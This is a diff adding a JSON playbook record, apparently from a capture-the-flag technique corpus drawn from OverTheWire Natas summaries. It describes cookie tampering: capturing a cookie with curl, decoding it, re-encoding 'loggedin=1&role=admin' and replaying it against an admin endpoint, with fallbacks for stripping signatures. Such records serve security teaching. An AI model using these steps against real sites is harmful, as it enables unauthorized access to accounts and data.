@@ -1,0 +1,366 @@
+{
+  "schema_version": "2.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [
+    "cookie tampering",
+    "cookie privilege escalation",
+    "client-side role cookie"
+  ],
+  "related_techniques": [
+    "cbc-bit-flipping",
+    "jwt"
+  ],
+  "required_evidence": [
+    {
+      "kind": "artifact",
+      "description": "Original cookie and decoded fields",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "artifact",
+      "description": "Modified cookie and privileged response",
+      "required": true,
+      "source": ""
+    }
+  ],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [
+      "Cookie format understood",
+      "Field modified and re-encoded",
+      "Privileged content or flag returned"
+    ],
+    "artifacts": [
+      "cookie values",
+      "privileged response"
+    ],
+    "confidence": "high"
+  },
+  "failure_modes": [
+    {
+      "symptom": "Modified cookie is rejected",
+      "likely_cause": "HMAC/signature or server-side session",
+      "alternative": "Test signature stripping or switch to CBC bit-flipping",
+      "next_technique": "cbc-bit-flipping"
+    }
+  ],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 10,
+    "max_minutes": 30,
+    "notes": "Depends on the number of encoding layers and whether a signature is present."
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [],
+  "id": "gap-cookie-tampering-privilege",
+  "technique_id": "TECH-C162C4C1218BE0DB",
+  "name": "Cookie tampering — edit client-side state for privilege",
+  "category": "web",
+  "schema_category": "",
+  "subcategory": "session",
+  "platform": "Cookie-based session and role state",
+  "difficulty": "easy",
+  "os": "",
+  "services": [
+    "http"
+  ],
+  "technologies": [
+    "HTTP",
+    "cookies",
+    "base64",
+    "hex",
+    "PHP",
+    "Flask"
+  ],
+  "description": "The application stores authorization state in a cookie the client can edit, such as loggedin=1, role=admin, or a base64/hex-encoded user record. Decode the format, change the field, re-encode it exactly, and replay the request to gain the protected view.",
+  "concept": "If the server trusts an unsigned client-side field for identity or role, editing the cookie is equivalent to editing the authorization decision.",
+  "objective": "Modify a cookie to reach a privileged page or another user's data.",
+  "prerequisites": [],
+  "indicators": [
+    "Cookie contains loggedin, role, admin, user, or an encoded blob",
+    "No HMAC/signature segment",
+    "Changing one field changes the UI or access",
+    "Base64/hex/URL-encoded cookie value"
+  ],
+  "flag_method": {
+    "method": "Read the privileged page returned with the tampered cookie.",
+    "location": "Admin or protected endpoint.",
+    "format": "PREFIX{placeholder}"
+  },
+  "lessons_learned": [
+    "Client-side state is editable; signing is what makes it trustworthy.",
+    "Re-encode with the exact same layer order and padding.",
+    "If the cookie is encrypted, use a bit-flipping or padding-oracle technique instead."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "Xempt404/overthewire-writeup-summaries",
+    "author": "Xempt404",
+    "license": "not stated",
+    "retrieved_at": "2026-12-02"
+  },
+  "source_urls": [],
+  "source_repository": "Xempt404/overthewire-writeup-summaries",
+  "author": "Xempt404",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Derived from OverTheWire Natas level summaries; not independently executed.",
+    "evidence": "Corpus notes from Xempt404/overthewire-writeup-summaries.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-02T11:56:54.998732+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Derived from OverTheWire Natas level summaries; not independently executed. Corpus notes from Xempt404/overthewire-writeup-summaries.",
+  "when": {
+    "signals": [
+      "client-side role cookie",
+      "loggedin flag",
+      "base64 cookie",
+      "no signature"
+    ],
+    "services": [
+      "http",
+      "https"
+    ],
+    "os": "",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "capture",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Capture the cookie and its format",
+      "action": "Log in and record Set-Cookie; identify encoding and field structure.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s -i -u '{user}:{pass}' 'http://{target}/' | grep -i '^set-cookie'",
+      "commands": [
+        {
+          "shell": "curl -s -i -u '{user}:{pass}' 'http://{target}/' | grep -i '^set-cookie'",
+          "description": "",
+          "expected": "Cookie name/value and an encoding hint (base64, hex, JSON, URL)."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Cookie name/value and an encoding hint (base64, hex, JSON, URL).",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use the browser devtools Application/Storage panel to inspect the same cookie.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "decode",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Decode the value",
+      "action": "Decode each layer and identify the authorization fields.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "import base64, urllib.parse\nv = '<cookie-value>'\nfor _ in range(3):\n    try:\n        v = base64.b64decode(v).decode()\n    except Exception:\n        break\nprint(urllib.parse.unquote(v))",
+      "language": "python",
+      "tool": "",
+      "expected": "Readable fields such as loggedin, role, or user.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try hex, URL decoding, and simple XOR if base64 fails.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "tamper",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Change the field and re-encode",
+      "action": "Set the privileged value and reproduce the original encoding exactly.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "import base64\nv = 'loggedin=1&role=admin'\nprint(base64.b64encode(v.encode()).decode())",
+      "language": "python",
+      "tool": "",
+      "expected": "A cookie of the same shape with the modified value.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Preserve padding, case, and separators; a changed length may break parsing.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "replay",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Replay with the modified cookie",
+      "action": "Send the request with the new cookie and compare the response.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s -H 'Cookie: <name>=<modified-value>' 'http://{target}/admin' | head -40",
+      "commands": [
+        {
+          "shell": "curl -s -H 'Cookie: <name>=<modified-value>' 'http://{target}/admin' | head -40",
+          "description": "",
+          "expected": "Privileged page or the flag instead of a login redirect."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Privileged page or the flag instead of a login redirect.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the value is signed, test a none/empty signature or a weak key before switching techniques.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "capture",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Capture the cookie and its format",
+      "action": "Log in and record Set-Cookie; identify encoding and field structure.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s -i -u '{user}:{pass}' 'http://{target}/' | grep -i '^set-cookie'",
+      "commands": [
+        {
+          "shell": "curl -s -i -u '{user}:{pass}' 'http://{target}/' | grep -i '^set-cookie'",
+          "description": "",
+          "expected": "Cookie name/value and an encoding hint (base64, hex, JSON, URL)."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Cookie name/value and an encoding hint (base64, hex, JSON, URL).",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use the browser devtools Application/Storage panel to inspect the same cookie.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "decode",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Decode the value",
+      "action": "Decode each layer and identify the authorization fields.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "import base64, urllib.parse\nv = '<cookie-value>'\nfor _ in range(3):\n    try:\n        v = base64.b64decode(v).decode()\n    except Exception:\n        break\nprint(urllib.parse.unquote(v))",
+      "language": "python",
+      "tool": "",
+      "expected": "Readable fields such as loggedin, role, or user.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Try hex, URL decoding, and simple XOR if base64 fails.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "tamper",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Change the field and re-encode",
+      "action": "Set the privileged value and reproduce the original encoding exactly.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "",
+      "commands": [],
+      "code": "import base64\nv = 'loggedin=1&role=admin'\nprint(base64.b64encode(v.encode()).decode())",
+      "language": "python",
+      "tool": "",
+      "expected": "A cookie of the same shape with the modified value.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Preserve padding, case, and separators; a changed length may break parsing.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "replay",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Replay with the modified cookie",
+      "action": "Send the request with the new cookie and compare the response.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "curl -s -H 'Cookie: <name>=<modified-value>' 'http://{target}/admin' | head -40",
+      "commands": [
+        {
+          "shell": "curl -s -H 'Cookie: <name>=<modified-value>' 'http://{target}/admin' | head -40",
+          "description": "",
+          "expected": "Privileged page or the flag instead of a login redirect."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Privileged page or the flag instead of a login redirect.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the value is signed, test a none/empty signature or a weak key before switching techniques.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "curl",
+    "Burp Suite",
+    "python3"
+  ],
+  "playbook_type": "technique",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-02T11:56:54.999050+00:00",
+  "updated_at": "2026-12-02T11:56:54.999056+00:00"
+}
